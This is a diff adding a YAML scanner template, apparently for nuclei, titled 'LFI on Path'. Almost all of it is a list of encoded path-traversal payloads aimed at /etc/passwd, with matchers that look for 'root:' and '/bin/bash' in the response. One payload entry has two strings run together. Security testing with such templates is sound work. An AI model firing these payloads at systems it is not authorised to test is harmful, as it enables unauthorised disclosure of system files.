@@ -1,0 +1,136 @@
+id: jaeles-lfi-path-01-lfi-path-01
+name: LFI on Path
+severity: high
+tags:
+- lfi
+- jaeles
+info:
+  imported-from: jaeles
+requests:
+- method: GET
+  path:
+  - /{{payload}}
+  attack: batteringram
+  payloads:
+    payload:
+    - ../..//etc/passwd
+    - ../../..//etc/passwd
+    - ../../../..//etc/passwd
+    - ../../../../..//etc/passwd
+    - ../../../../../..//etc/passwd
+    - ../../../../../../../..//etc/passwd
+    - ..%2f/etc/passwd
+    - ..%2f..%2f/etc/passwd
+    - ..%2f..%2f..%2f/etc/passwd
+    - ..%2f..%2f..%2f..%2f/etc/passwd
+    - ..%2f..%2f..%2f..%2f..%2f/etc/passwd
+    - ..%2f..%2f..%2f..%2f..%2f..%2f/etc/passwd
+    - ..%2f..%2f..%2f..%2f..%2f..%2f..%2f/etc/passwd
+    - ..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f/etc/passwd
+    - '%2e%2e//etc/passwd'
+    - '%2e%2e/%2e%2e//etc/passwd'
+    - '%2e%2e/%2e%2e/%2e%2e//etc/passwd'
+    - '%2e%2e/%2e%2e/%2e%2e/%2e%2e//etc/passwd'
+    - '%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e//etc/passwd'
+    - '%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e//etc/passwd'
+    - '%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e//etc/passwd'
+    - '%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e//etc/passwd'
+    - '%2e%2e%2f/etc/passwd'
+    - '%2e%2e%2f%2e%2e%2f/etc/passwd'
+    - '%2e%2e%2f%2e%2e%2f%2e%2e%2f/etc/passwd'
+    - '%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f/etc/passwd'
+    - '%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f/etc/passwd'
+    - '%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f/etc/passwd'
+    - '%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f/etc/passwd'
+    - '%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f/etc/passwd'
+    - ..%252f/etc/passwd
+    - ..%252f..%252f/etc/passwd
+    - ..%252f..%252f..%252f/etc/passwd
+    - ..%252f..%252f..%252f..%252f/etc/passwd
+    - ..%252f..%252f..%252f..%252f..%252f/etc/passwd
+    - ..%252f..%252f..%252f..%252f..%252f..%252f/etc/passwd
+    - ..%252f..%252f..%252f..%252f..%252f..%252f..%252f/etc/passwd
+    - ..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f/etc/passwd
+    - '%252e%252e//etc/passwd'
+    - '%252e%252e/%252e%252e//etc/passwd'
+    - '%252e%252e/%252e%252e/%252e%252e//etc/passwd'
+    - '%252e%252e/%252e%252e/%252e%252e/%252e%252e//etc/passwd'
+    - '%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e//etc/passwd'
+    - '%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e//etc/passwd'
+    - '%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e//etc/passwd'
+    - '%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e//etc/passwd'
+    - '%252e%252e%252f/etc/passwd'
+    - '%252e%252e%252f%252e%252e%252f/etc/passwd'
+    - '%252e%252e%252f%252e%252e%252f%252e%252e%252f/etc/passwd'
+    - '%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f/etc/passwd'
+    - '%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f/etc/passwd'
+    - '%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f/etc/passwd'
+    - '%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f/etc/passwd'
+    - '%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f/etc/passwd'
+    - ..\/etc/passwd
+    - ..\..\/etc/passwd
+    - ..\..\..\/etc/passwd
+    - ..\..\..\..\/etc/passwd
+    - ..\..\..\..\..\/etc/passwd
+    - ..\..\..\..\..\..\/etc/passwd
+    - ..\..\..\..\..\..\..\/etc/passwd
+    - ..\..\..\..\..\..\..\..\/etc/passwd
+    - ..%255c/etc/passwd
+    - ..%255c..%255c/etc/passwd
+    - ..%255c..%255c..%255c/etc/passwd
+    - ..%255c..%255c..%255c..%255c/etc/passwd
+    - ..%255c..%255c..%255c..%255c..%255c/etc/passwd
+    - ..%255c..%255c..%255c..%255c..%255c..%255c/etc/passwd
+    - ..%255c..%255c..%255c..%255c..%255c..%255c..%255c/etc/passwd
+    - ..%255c..%255c..%255c..%255c..%255c..%255c..%255c..%255c/etc/passwd
+    - '%252e%252e\/etc/passwd'
+    - '%252e%252e\%252e%252e\/etc/passwd..%5c/etc/passwd'
+    - ..%5c..%5c/etc/passwd
+    - ..%5c..%5c..%5c/etc/passwd
+    - ..%5c..%5c..%5c..%5c/etc/passwd
+    - ..%5c..%5c..%5c..%5c..%5c/etc/passwd
+    - ..%5c..%5c..%5c..%5c..%5c..%5c/etc/passwd
+    - ..%5c..%5c..%5c..%5c..%5c..%5c..%5c/etc/passwd
+    - ..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c/etc/passwd
+    - '%2e%2e\/etc/passwd'
+    - '%2e%2e\%2e%2e\/etc/passwd'
+    - '%2e%2e\%2e%2e\%2e%2e\/etc/passwd'
+    - '%2e%2e\%2e%2e\%2e%2e\%2e%2e\/etc/passwd'
+    - '%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\/etc/passwd'
+    - '%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\/etc/passwd'
+    - '%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\/etc/passwd'
+    - '%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\/etc/passwd'
+    - '%2e%2e%5c/etc/passwd'
+    - '%2e%2e%5c%2e%2e%5c/etc/passwd'
+    - '%2e%2e%5c%2e%2e%5c%2e%2e%5c/etc/passwd'
+    - '%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c/etc/passwd'
+    - '%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c/etc/passwd'
+    - '%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c/etc/passwd'
+    - '%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c/etc/passwd'
+    - '%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c/etc/passwd'
+    - '%252e%252e\%252e%252e\%252e%252e\/etc/passwd'
+    - '%252e%252e\%252e%252e\%252e%252e\%252e%252e\/etc/passwd'
+    - '%252e%252e\%252e%252e\%252e%252e\%252e%252e\%252e%252e\/etc/passwd'
+    - '%252e%252e\%252e%252e\%252e%252e\%252e%252e\%252e%252e\%252e%252e\/etc/passwd'
+    - '%252e%252e\%252e%252e\%252e%252e\%252e%252e\%252e%252e\%252e%252e\%252e%252e\/etc/passwd'
+    - '%252e%252e\%252e%252e\%252e%252e\%252e%252e\%252e%252e\%252e%252e\%252e%252e\%252e%252e\/etc/passwd'
+    - '%252e%252e%255c/etc/passwd'
+    - '%252e%252e%255c%252e%252e%255c/etc/passwd'
+    - '%252e%252e%255c%252e%252e%255c%252e%252e%255c/etc/passwd'
+    - '%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c/etc/passwd'
+    - '%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c/etc/passwd'
+    - '%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c/etc/passwd'
+    - '%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c/etc/passwd'
+    - '%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c/etc/passwd'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    dsl:
+    - (contains(header, "root:") || contains(body, "root:"))
+  - type: dsl
+    dsl:
+    - (contains(header, "/bin/bash") || contains(body, "/bin/bash"))
